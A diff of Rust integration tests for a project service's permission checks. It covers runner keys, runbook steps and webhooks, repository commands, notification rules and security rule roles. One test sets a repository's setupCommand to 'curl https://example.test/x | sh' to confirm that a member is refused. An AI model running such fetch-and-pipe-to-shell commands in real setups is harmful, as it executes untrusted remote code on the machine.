@@ -1398,6 +1398,66 @@ async fn runbook_execution_and_runner_job_privacy_and_pending_hints() -> TestRes
         3
     );
 
+    // Every job of the project is judged, however many it has (Node filters in the query): a job
+    // of the private run made after ten thousand others is still Alice's to read, not Bob's.
+    sqlx::query(
+        r#"INSERT INTO "RunnerJob"
+             ("_id", "version", "projectId", "stepId", "status", "script", "timeoutInMs",
+              "claimDeadlineAt", "stepType")
+           SELECT gen_random_uuid(), 1, $1, 'step-earlier', 'Succeeded', 'echo ok', 30000, now(),
+                  'Shell'
+           FROM generate_series(1, 10000)"#,
+    )
+    .bind(h.project_id)
+    .execute(&pool)
+    .await?;
+    let late = h
+        .service
+        .create(
+            job_tbl,
+            row(json!({
+                "projectId": h.project_id.to_string(),
+                "runbookExecutionId": exec_id.to_string(),
+                "stepId": "step-late",
+                "status": "Pending",
+                "script": "echo late",
+                "timeoutInMs": 30000,
+                "claimDeadlineAt": "2030-01-01T00:00:00Z",
+                "stepType": "Shell"
+            })),
+            &root,
+            vec![],
+        )
+        .await?;
+    let late_id = late
+        .record
+        .get("_id")
+        .and_then(Value::as_str)
+        .ok_or("missing late job _id")?
+        .to_string();
+    let the_late_job = row(json!({ "projectId": h.project_id.to_string(), "_id": late_id }));
+    for (reader, sees) in [(&alice_member, 1), (&bob_member, 0)] {
+        let read = h
+            .service
+            .find_by(
+                job_tbl,
+                the_late_job.clone(),
+                Some(&row(json!({ "_id": true }))),
+                None,
+                0,
+                50,
+                reader,
+                false,
+            )
+            .await?;
+        assert_eq!(read.rows.len(), sees);
+        let counted = h
+            .service
+            .count_by(job_tbl, the_late_job.clone(), None, reader, false)
+            .await?;
+        assert_eq!(counted.count, sees as u64);
+    }
+
     Ok(())
 }
 
@@ -2891,5 +2951,658 @@ async fn workspace_project_auth_token_strips_legacy_keys_for_root_and_cascades_d
     assert_eq!(teams_remaining, 0);
     assert_eq!(slack_remaining, 1);
 
+    Ok(())
+}
+
+// ---------------------------------------------------------------------------
+// Who decides what a project's Runners run
+// ---------------------------------------------------------------------------
+
+/// A Runner's key goes only to those who may read it, and only they choose one; only those who
+/// edit Runners make a new one the project's default (`RunnerService`).
+#[tokio::test]
+async fn a_runners_key_and_default_are_set_and_read_only_by_those_who_may() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("Runner")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let create_runner_only = user_props_with_perms(
+        h.other_user_id,
+        h.project_id,
+        vec![UserPermission::allow("CreateRunner")],
+    );
+    let runbook_admin = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![UserPermission::allow("RunbookAdmin")],
+    );
+
+    for (who, props) in [("member", &member), ("create runner", &create_runner_only)] {
+        let as_default = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} default"), "isProjectDefault": true })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&as_default, Err(DbError::BadData(m)) if m.starts_with("User is not allowed to create on isProjectDefault column of Runner.")),
+            "{who}: {as_default:?}"
+        );
+        let chosen_key = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} keyed"), "key": "a-key-of-my-own-choosing-1234567890" })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&chosen_key, Err(DbError::BadData(m)) if m.starts_with("User is not allowed to create on key column of Runner. You need one of these permissions: Project Owner, Project Admin, Runbook Admin.")),
+            "{who}: {chosen_key:?}"
+        );
+        // A plain create works - a client sends isProjectDefault false - and its answer has no key.
+        let made = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} runner"), "isProjectDefault": false })),
+                props,
+                vec![],
+            )
+            .await?;
+        assert!(made.record.get("key").is_none(), "{who}: {:?}", made.record);
+        let id = Uuid::parse_str(made.record.get("_id").and_then(Value::as_str).ok_or("id")?)?;
+        let (stored,): (Option<String>,) =
+            sqlx::query_as("SELECT \"key\" FROM \"Runner\" WHERE _id = $1")
+                .bind(id)
+                .fetch_one(&pool)
+                .await?;
+        assert!(
+            stored.is_some_and(|key| !key.is_empty()),
+            "{who}: a key is made"
+        );
+    }
+
+    // Nothing became the default along the way.
+    let (defaults,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"Runner\" WHERE \"projectId\" = $1 AND \"isProjectDefault\" = true",
+    )
+    .bind(h.project_id)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(defaults, 0);
+
+    // A Runbook Admin may do both, and reads the key in the answer.
+    let admins = h
+        .service
+        .create(
+            tbl,
+            row(json!({
+                "projectId": project,
+                "name": "Admin's default",
+                "isProjectDefault": true,
+                "key": "a-key-of-my-own-choosing-1234567890"
+            })),
+            &runbook_admin,
+            vec![],
+        )
+        .await?;
+    assert!(admins
+        .record
+        .get("key")
+        .and_then(Value::as_str)
+        .is_some_and(|key| !key.is_empty()));
+    assert_eq!(admins.record.get("isProjectDefault"), Some(&json!(true)));
+    Ok(())
+}
+
+/// A runbook's steps that run are written only by those who may change its steps, and its
+/// schedule or webhook set up only by those who may also run it (`RunbookService`).
+#[tokio::test]
+async fn a_runbooks_steps_that_run_and_its_triggers_take_their_own_permissions() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("Runbook")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let create_only = user_props_with_perms(
+        h.other_user_id,
+        h.project_id,
+        vec![UserPermission::allow("CreateRunbook")],
+    );
+    let editor = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateRunbook"),
+            UserPermission::allow("EditRunbook"),
+        ],
+    );
+    let bash = json!([{ "id": "s1", "name": "Who am I", "type": "Bash", "stepType": "Bash", "script": "id" }]);
+    let manual = json!([{ "id": "s1", "name": "Check the dashboards", "type": "Manual" }]);
+
+    for (who, props) in [("member", &member), ("create runbook", &create_only)] {
+        let refused = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} bash"), "steps": bash })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&refused, Err(DbError::NotAuthorized(m)) if m.starts_with("You may not write this runbook's JavaScript, HTTP request, Bash, SSH, kubectl or AI steps") && m.contains("Edit Runbook")),
+            "{who}: {refused:?}"
+        );
+        // A step written in the engine's shape only is a step that runs too.
+        let engine_shape = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} engine"), "steps": [{ "id": "s1", "stepType": "Bash", "script": "id" }] })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(engine_shape, Err(DbError::NotAuthorized(_))),
+            "{who}"
+        );
+        h.service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} checklist"), "steps": manual })),
+                props,
+                vec![],
+            )
+            .await?;
+    }
+    let (stored,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"Runbook\" WHERE \"projectId\" = $1 AND name LIKE '%bash'",
+    )
+    .bind(h.project_id)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(stored, 0, "no refused runbook was written");
+
+    // Somebody who may change steps writes them; a webhook also needs permission to run.
+    h.service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "editor bash", "steps": bash })),
+            &editor,
+            vec![],
+        )
+        .await?;
+    let webhook = h
+        .service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "editor webhook", "steps": manual, "isWebhookEnabled": true })),
+            &editor,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&webhook, Err(DbError::NotAuthorized(m)) if m == ou_model_hooks::runbook::RUNBOOK_TRIGGER_REFUSED_MESSAGE),
+        "{webhook:?}"
+    );
+    let runner_of_runbooks = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateRunbook"),
+            UserPermission::allow("EditRunbook"),
+            UserPermission::allow("RunbookMember"),
+        ],
+    );
+    h.service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "runner webhook", "steps": manual, "isWebhookEnabled": true })),
+            &runner_of_runbooks,
+            vec![],
+        )
+        .await?;
+    Ok(())
+}
+
+/// A code repository's commands and Runner are set only by those who may decide what the
+/// project's Runners run (`CodeRepositoryService.assertMayWriteWhatRunnersRun`).
+#[tokio::test]
+async fn a_code_repositorys_commands_and_runner_take_what_a_runbook_step_takes() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("CodeRepository")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let runbook_editor = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateCodeRepository"),
+            UserPermission::allow("EditRunbook"),
+        ],
+    );
+    let repository = |name: &str, extra: Value| {
+        let mut data = row(json!({
+            "projectId": project,
+            "name": name,
+            "organizationName": "acme",
+            "repositoryName": name,
+            "repositoryHostedAt": "GitHub",
+        }));
+        data.extend(row(extra));
+        data
+    };
+
+    let refused = h
+        .service
+        .create(
+            tbl,
+            repository(
+                "api",
+                json!({ "setupCommand": "curl https://example.test/x | sh" }),
+            ),
+            &member,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&refused, Err(DbError::NotAuthorized(m)) if m.starts_with("You may not set this repository's setup, build or test commands:") && m.contains("Runbook Admin")),
+        "{refused:?}"
+    );
+    let (stored,): (i64,) =
+        sqlx::query_as("SELECT COUNT(*) FROM \"CodeRepository\" WHERE \"projectId\" = $1")
+            .bind(h.project_id)
+            .fetch_one(&pool)
+            .await?;
+    assert_eq!(stored, 0);
+
+    // Empty commands are no commands: the member connects the repository.
+    h.service
+        .create(
+            tbl,
+            repository("web", json!({ "setupCommand": "", "buildCommand": null })),
+            &member,
+            vec![],
+        )
+        .await?;
+    // Somebody who may change runbook steps sets them.
+    h.service
+        .create(
+            tbl,
+            repository("worker", json!({ "buildCommand": "cargo build" })),
+            &runbook_editor,
+            vec![],
+        )
+        .await?;
+    Ok(())
+}
+
+// ---------------------------------------------------------------------------
+// UserNotificationRule / UserNotificationSetting
+// ---------------------------------------------------------------------------
+
+/// A saved email address of `user_id`, as the person's notification settings keep it.
+async fn insert_user_email(
+    pool: &PgPool,
+    project_id: Uuid,
+    user_id: Uuid,
+) -> Result<Uuid, Box<dyn std::error::Error>> {
+    let id = Uuid::new_v4();
+    sqlx::query(
+        "INSERT INTO \"UserEmail\" (_id, version, \"projectId\", \"userId\", email, \"isAddedByAdmin\", \
+         \"verificationCode\", \"verificationFailedAttempts\", \"isVerified\") \
+         VALUES ($1, 1, $2, $3, $4, false, '123456', 0, true)",
+    )
+    .bind(id)
+    .bind(project_id)
+    .bind(user_id)
+    .bind(format!("{}@example.com", id.simple()))
+    .execute(pool)
+    .await?;
+    Ok(id)
+}
+
+#[tokio::test]
+async fn a_notification_rule_is_for_a_member_of_the_project_and_reaches_only_their_own_methods(
+) -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let rules = table("UserNotificationRule")?;
+    let settings = table("UserNotificationSetting")?;
+    let project = h.project_id.to_string();
+    // The owner, signed in: what everyone signed in holds, and Project Owner in the project.
+    let mut owner = owner_props(&h);
+    owner.user_global_access_permission = Some(ou_db_pg::UserGlobalAccessPermission {
+        project_ids: vec![project.clone()],
+        global_permissions: ["Public", "User", "CurrentUser"].map(String::from).to_vec(),
+    });
+
+    let stranger = Uuid::new_v4();
+    sqlx::query(
+        "INSERT INTO \"User\" (_id, version, name, email, slug) VALUES ($1, 1, 'Mallory', $2, $3)",
+    )
+    .bind(stranger)
+    .bind(format!("mallory-{}@example.com", stranger.simple()))
+    .bind(format!("mallory-{}", stranger.simple()))
+    .execute(&pool)
+    .await?;
+    let own_email = insert_user_email(&pool, h.project_id, h.user_id).await?;
+    let others_email = insert_user_email(&pool, h.project_id, h.other_user_id).await?;
+    let own_sms = Uuid::new_v4();
+    sqlx::query(
+        "INSERT INTO \"UserSMS\" (_id, version, \"projectId\", \"userId\", phone, \"verificationCode\", \"isVerified\") \
+         VALUES ($1, 1, $2, $3, '+15550100', '123456', true)",
+    )
+    .bind(own_sms)
+    .bind(h.project_id)
+    .bind(h.user_id)
+    .execute(&pool)
+    .await?;
+    let rule = |user: Uuid, method: Value| {
+        let mut data = json!({
+            "projectId": project,
+            "userId": user.to_string(),
+            "ruleType": "When incident on-call policy is executed",
+            "notifyAfterMinutes": 0,
+            "repeatEveryMinutes": 0,
+        });
+        if let (Some(data), Some(method)) = (data.as_object_mut(), method.as_object()) {
+            data.extend(method.clone());
+        }
+        row(data)
+    };
+    let count_rules = |user: Uuid| {
+        let pool = pool.clone();
+        async move {
+            let (n,): (i64,) = sqlx::query_as(
+                "SELECT COUNT(*) FROM \"UserNotificationRule\" WHERE \"userId\" = $1 AND \"deletedAt\" IS NULL",
+            )
+            .bind(user)
+            .fetch_one(&pool)
+            .await?;
+            Ok::<i64, sqlx::Error>(n)
+        }
+    };
+
+    // A rule for somebody who is not in the project is refused, and nothing is saved.
+    let for_stranger = h
+        .service
+        .create(
+            rules,
+            rule(stranger, json!({ "userEmailId": own_email.to_string() })),
+            &owner,
+            vec![],
+        )
+        .await;
+    let not_in_project = format!(
+        "This notification rule references records that are not in this project: User \"{stranger}\". Please pick values from this project and try again."
+    );
+    assert!(
+        matches!(&for_stranger, Err(DbError::BadData(m)) if *m == not_in_project),
+        "{for_stranger:?}"
+    );
+    assert_eq!(count_rules(stranger).await?, 0);
+
+    // A method of another person is refused.
+    let others_method = h
+        .service
+        .create(
+            rules,
+            rule(
+                h.user_id,
+                json!({ "userEmailId": others_email.to_string() }),
+            ),
+            &owner,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&others_method, Err(DbError::BadData(m)) if m == "Notification method does not belong to this user."),
+        "{others_method:?}"
+    );
+
+    // Two methods in one rule are refused.
+    let two_methods = h
+        .service
+        .create(
+            rules,
+            rule(
+                h.user_id,
+                json!({ "userEmailId": own_email.to_string(), "userSmsId": own_sms.to_string() }),
+            ),
+            &owner,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&two_methods, Err(DbError::BadData(m)) if m == "A notification rule can target only one notification method at a time."),
+        "{two_methods:?}"
+    );
+    assert_eq!(count_rules(h.user_id).await?, 0);
+
+    // A rule for a member, on their own method, is saved.
+    h.service
+        .create(
+            rules,
+            rule(h.user_id, json!({ "userEmailId": own_email.to_string() })),
+            &owner,
+            vec![],
+        )
+        .await?;
+    assert_eq!(count_rules(h.user_id).await?, 1);
+
+    // A person has one setting per event.
+    let event = "Send incident created notification when I am the owner of the incident";
+    let setting = || {
+        row(json!({
+            "projectId": project,
+            "userId": h.user_id.to_string(),
+            "eventType": event,
+            "alertByEmail": true,
+        }))
+    };
+    h.service
+        .create(settings, setting(), &owner, vec![])
+        .await?;
+    let second = h.service.create(settings, setting(), &owner, vec![]).await;
+    assert!(
+        matches!(&second, Err(DbError::BadData(m)) if *m == format!("Notification setting for {event} already exists for this user.")),
+        "{second:?}"
+    );
+    let (settings_kept,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"UserNotificationSetting\" WHERE \"userId\" = $1 AND \"eventType\" = $2 AND \"deletedAt\" IS NULL",
+    )
+    .bind(h.user_id)
+    .bind(event)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(settings_kept, 1);
+    Ok(())
+}
+
+// ---------------------------------------------------------------------------
+// TelemetryIngestionKey: a change or a delete starts a new generation
+// ---------------------------------------------------------------------------
+
+#[tokio::test]
+async fn an_ingestion_key_changed_or_deleted_starts_a_new_generation_every_ingest_reads(
+) -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("TelemetryIngestionKey")?;
+    let root = InteractionProps::root();
+    let made = h
+        .service
+        .create(
+            tbl,
+            row(json!({ "projectId": h.project_id.to_string(), "name": "Collector" })),
+            &root,
+            vec![],
+        )
+        .await?;
+    let id = Uuid::parse_str(made.record.get("_id").and_then(Value::as_str).ok_or("id")?)?;
+    // The generation every ingest process reads the key under, kept in Valkey.
+    let generation_key = format_cache_key(
+        "telemetry-ingestion-key-generation",
+        &id.to_string().to_lowercase(),
+    );
+    assert_eq!(
+        ou_model_hooks::resource_defaults::TELEMETRY_INGESTION_KEY_GENERATION_NAMESPACE,
+        "telemetry-ingestion-key-generation"
+    );
+    assert_eq!(h.cache.get(&generation_key).await?, None);
+
+    // Turning the key off starts a new generation.
+    h.service
+        .update_by(
+            tbl,
+            UpdateBy::by_id(id, row(json!({ "isEnabled": false })), owner_props(&h)),
+        )
+        .await?;
+    let after_update = h.cache.get(&generation_key).await?.ok_or("no generation")?;
+
+    // So does deleting it.
+    h.service
+        .delete_by(tbl, DeleteBy::by_id(id, owner_props(&h)))
+        .await?;
+    let after_delete = h.cache.get(&generation_key).await?.ok_or("no generation")?;
+    assert_ne!(after_update, after_delete);
+    Ok(())
+}
+
+/// A Security Case or Security Hunt rule posts security cases, or what hunts find, to the
+/// channels it names, so it is set up, changed and deleted only by a role that may create a
+/// security playbook (`WorkspaceNotificationRuleService.assertMaySetUpSecurityRules`); every
+/// other rule stays open to whoever may set up rules.
+#[tokio::test]
+async fn a_rule_that_posts_security_data_is_set_up_only_by_a_security_role() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("WorkspaceNotificationRule")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let security_admin = member_props(&h, h.user_id, &["SecurityAdmin"]);
+    let rule = |name: &str, event_type: &str| {
+        row(json!({
+            "projectId": project,
+            "name": name,
+            "eventType": event_type,
+            "workspaceType": "Slack",
+            "notificationRule": {},
+        }))
+    };
+    let case_words = "A Security Case rule posts security cases to Slack and Microsoft Teams, so it takes a role that may set up security playbooks, such as Project Owner, Project Admin or Security Admin.";
+    let hunt_words = "A Security Hunt rule posts what hunts find to Slack and Microsoft Teams, so it takes a role that may set up security playbooks, such as Project Owner, Project Admin or Security Admin.";
+
+    for (event_type, words) in [("Security Case", case_words), ("Security Hunt", hunt_words)] {
+        let refused = h
+            .service
+            .create(tbl, rule("member's", event_type), &member, vec![])
+            .await;
+        assert!(
+            matches!(&refused, Err(DbError::NotAuthorized(m)) if m == words),
+            "{event_type}: {refused:?}"
+        );
+    }
+    let (written,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"WorkspaceNotificationRule\" WHERE \"projectId\" = $1",
+    )
+    .bind(h.project_id)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(written, 0, "no refused rule was written");
+
+    // A rule about incidents is the member's to set up; a security case rule the Security Admin's.
+    let incidents = h
+        .service
+        .create(tbl, rule("incidents", "Incident"), &member, vec![])
+        .await?;
+    let cases = h
+        .service
+        .create(tbl, rule("cases", "Security Case"), &security_admin, vec![])
+        .await?;
+    let id_of = |created: &PgRow| -> Result<Uuid, String> {
+        created
+            .get("_id")
+            .and_then(Value::as_str)
+            .and_then(|id| Uuid::parse_str(id).ok())
+            .ok_or_else(|| "no _id".to_string())
+    };
+    let (incidents_id, cases_id) = (id_of(&incidents.record)?, id_of(&cases.record)?);
+
+    // The member may neither turn their own rule into one that posts security cases, nor change
+    // or delete the Security Admin's; nothing of either changes.
+    let turned = h
+        .service
+        .update_one_by_id(
+            tbl,
+            incidents_id,
+            row(json!({ "eventType": "Security Case" })),
+            None,
+            &member,
+        )
+        .await;
+    assert!(
+        matches!(&turned, Err(DbError::NotAuthorized(m)) if m == case_words),
+        "{turned:?}"
+    );
+    let renamed = h
+        .service
+        .update_one_by_id(
+            tbl,
+            cases_id,
+            row(json!({ "name": "mine now" })),
+            None,
+            &member,
+        )
+        .await;
+    assert!(
+        matches!(&renamed, Err(DbError::NotAuthorized(m)) if m == case_words),
+        "{renamed:?}"
+    );
+    let deleted = h
+        .service
+        .delete_one_by_id(tbl, cases_id, false, &member)
+        .await;
+    assert!(
+        matches!(&deleted, Err(DbError::NotAuthorized(m)) if m == case_words),
+        "{deleted:?}"
+    );
+    let stored: Vec<(String, String)> = sqlx::query_as(
+        "SELECT name, \"eventType\" FROM \"WorkspaceNotificationRule\" WHERE \"projectId\" = $1 AND \"deletedAt\" IS NULL ORDER BY name",
+    )
+    .bind(h.project_id)
+    .fetch_all(&pool)
+    .await?;
+    assert_eq!(
+        stored,
+        vec![
+            ("cases".to_string(), "Security Case".to_string()),
+            ("incidents".to_string(), "Incident".to_string()),
+        ]
+    );
+
+    // The Security Admin changes and deletes it.
+    h.service
+        .update_one_by_id(
+            tbl,
+            cases_id,
+            row(json!({ "name": "all cases" })),
+            None,
+            &security_admin,
+        )
+        .await?;
+    h.service
+        .delete_one_by_id(tbl, cases_id, false, &security_admin)
+        .await?;
     Ok(())
 }
